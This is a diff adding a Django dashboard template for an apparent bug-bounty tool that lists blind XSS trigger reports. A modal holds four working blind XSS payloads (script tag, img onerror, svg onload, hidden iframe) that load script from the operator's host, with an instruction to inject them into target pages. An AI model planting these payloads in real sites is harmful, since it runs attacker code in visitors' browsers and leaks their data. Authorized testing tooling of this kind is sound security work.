@@ -1,0 +1,109 @@
+{% extends 'dashboard/base.html' %}
+{% block title %}BXSS Reports — BBPanel{% endblock %}
+{% block content %}
+<div class="p-6 md:p-8">
+    <div class="mb-8">
+        <h1 class="text-2xl font-bold text-white">Blind XSS Trigger Reports</h1>
+        <p class="text-sm text-zinc-400 mt-1">{{ total_reports_count }} total report{{ total_reports_count|pluralize }}</p>
+    </div>
+
+    {% if bxss_host %}
+    <div class="mb-6 max-w-3xl mx-auto" x-data="{ payloadOpen: false }">
+        <div @click="payloadOpen = true" class="rounded-xl border border-zinc-700 bg-zinc-900/80 p-4 cursor-pointer hover:border-emerald-500/40 transition-all duration-200">
+            <div class="flex items-center justify-between">
+                <div>
+                    <p class="text-xs text-zinc-500 mb-1">BXSS Payload URL</p>
+                    <code class="text-sm text-emerald-400 font-mono break-all select-all">{{ bxss_host }}</code>
+                </div>
+                <span class="text-xs text-zinc-600">Click for payloads</span>
+            </div>
+        </div>
+
+        <div x-show="payloadOpen" x-cloak class="fixed inset-0 z-50 flex items-center justify-center bg-black/60 backdrop-blur-sm p-4" @click.self="payloadOpen = false">
+            <div class="w-full max-w-lg rounded-xl border border-zinc-700 bg-zinc-900 shadow-2xl p-6 max-h-[80vh] overflow-y-auto">
+                <div class="flex items-center justify-between mb-4">
+                    <h2 class="text-lg font-semibold text-white">BXSS Payloads</h2>
+                    <button @click="payloadOpen = false" class="text-zinc-400 hover:text-zinc-200 transition-colors cursor-pointer">
+                        <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 20 20" fill="currentColor" class="size-5"><path d="M6.28 5.22a.75.75 0 0 0-1.06 1.06L8.94 10l-3.72 3.72a.75.75 0 1 0 1.06 1.06L10 11.06l3.72 3.72a.75.75 0 1 0 1.06-1.06L11.06 10l3.72-3.72a.75.75 0 0 0-1.06-1.06L10 8.94 6.28 5.22Z"/></svg>
+                    </button>
+                </div>
+                <p class="text-xs text-zinc-500 mb-3">Inject these payloads into target pages. Replace <code class="text-emerald-400">BXSS_HOST</code> with <code class="text-emerald-400">{{ bxss_host }}</code></p>
+                <div class="space-y-3">
+                    {% with host=bxss_host %}
+                    <div class="rounded-lg bg-zinc-800 p-3">
+                        <p class="text-xs text-zinc-500 mb-1">Script tag injection</p>
+                        <pre class="bg-zinc-950 rounded p-2 text-xs text-zinc-300 font-mono overflow-x-auto">&lt;script src="http://{{ host }}/"&gt;&lt;/script&gt;</pre>
+                    </div>
+                    <div class="rounded-lg bg-zinc-800 p-3">
+                        <p class="text-xs text-zinc-500 mb-1">Image onerror</p>
+                        <pre class="bg-zinc-950 rounded p-2 text-xs text-zinc-300 font-mono overflow-x-auto">&lt;img src=x onerror="var s=document.createElement('script');s.src='http://{{ host }}/';document.head.appendChild(s)"&gt;</pre>
+                    </div>
+                    <div class="rounded-lg bg-zinc-800 p-3">
+                        <p class="text-xs text-zinc-500 mb-1">SVG onload</p>
+                        <pre class="bg-zinc-950 rounded p-2 text-xs text-zinc-300 font-mono overflow-x-auto">&lt;svg onload="var s=document.createElement('script');s.src='http://{{ host }}/';document.head.appendChild(s)"&gt;</pre>
+                    </div>
+                    <div class="rounded-lg bg-zinc-800 p-3">
+                        <p class="text-xs text-zinc-500 mb-1">Iframe injection</p>
+                        <pre class="bg-zinc-950 rounded p-2 text-xs text-zinc-300 font-mono overflow-x-auto">&lt;iframe src="http://{{ host }}/" style="display:none"&gt;&lt;/iframe&gt;</pre>
+                    </div>
+                    {% endwith %}
+                </div>
+            </div>
+        </div>
+    </div>
+    {% endif %}
+
+    <div class="flex flex-col gap-3 max-w-3xl mx-auto">
+        {% if not unread_reports and not read_reports %}
+        <div class="flex flex-col items-center justify-center py-16 text-center">
+            <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="currentColor" class="size-10 text-zinc-700 mb-3">
+                <path fill-rule="evenodd" d="M2.25 12c0-5.385 4.365-9.75 9.75-9.75s9.75 4.365 9.75 9.75-4.365 9.75-9.75 9.75S2.25 17.385 2.25 12Zm13.36-1.814a.75.75 0 1 0-1.22-.872l-3.236 4.53L9.53 12.22a.75.75 0 0 0-1.06 1.06l2.25 2.25a.75.75 0 0 0 1.14-.094l3.75-5.25Z" clip-rule="evenodd" />
+            </svg>
+            <p class="text-lg text-zinc-400">No reports yet</p>
+            <p class="text-sm text-zinc-500 mt-1">Triggered BXSS payloads will appear here</p>
+        </div>
+        {% endif %}
+
+        {% for report in unread_reports %}
+        <a href="{% url 'dashboard:inbox' %}/reports/{{ report.id }}" class="no-underline">
+            <div class="rounded-xl border border-emerald-500/30 bg-zinc-900/80 p-4 hover:border-emerald-500/50 hover:bg-zinc-900 transition-all duration-200 cursor-pointer">
+                <div class="flex items-start justify-between gap-3">
+                    <div class="min-w-0 flex-1">
+                        <div class="flex items-center gap-2 mb-1">
+                            <span class="flex h-2 w-2 rounded-full bg-emerald-400 animate-pulse shrink-0"></span>
+                            <span class="text-sm font-semibold text-emerald-400 truncate">{{ report.origin }}</span>
+                        </div>
+                        <p class="text-xs text-zinc-500 truncate">User-Agent: {{ report.useragent }}</p>
+                    </div>
+                    <span class="text-xs bg-emerald-500/10 text-emerald-400 px-2.5 py-1 rounded-full font-medium shrink-0">New</span>
+                </div>
+                <p class="text-xs text-zinc-600 mt-2"><time class="local-time" datetime="{{ report.timestamp|date:'c' }}">{{ report.timestamp }}</time></p>
+            </div>
+        </a>
+        {% endfor %}
+
+        {% if unread_reports and read_reports %}
+        <div class="flex items-center gap-3 py-2">
+            <hr class="flex-1 border-zinc-800">
+            <span class="text-xs text-zinc-500 font-medium">Read</span>
+            <hr class="flex-1 border-zinc-800">
+        </div>
+        {% endif %}
+
+        {% for report in read_reports %}
+        <a href="{% url 'dashboard:inbox' %}/reports/{{ report.id }}" class="no-underline">
+            <div class="rounded-xl border border-zinc-800 bg-zinc-900/50 p-4 hover:border-zinc-700 hover:bg-zinc-900/80 transition-all duration-200 cursor-pointer">
+                <div class="flex items-start justify-between gap-3">
+                    <div class="min-w-0 flex-1">
+                        <p class="text-sm font-medium text-zinc-400 truncate">{{ report.origin }}</p>
+                        <p class="text-xs text-zinc-600 truncate">User-Agent: {{ report.useragent }}</p>
+                    </div>
+                    <span class="text-xs bg-zinc-800 text-zinc-500 px-2.5 py-1 rounded-full font-medium shrink-0">Read</span>
+                </div>
+                <p class="text-xs text-zinc-700 mt-2"><time class="local-time" datetime="{{ report.timestamp|date:'c' }}">{{ report.timestamp }}</time></p>
+            </div>
+        </a>
+        {% endfor %}
+    </div>
+</div>
+{% endblock content %}
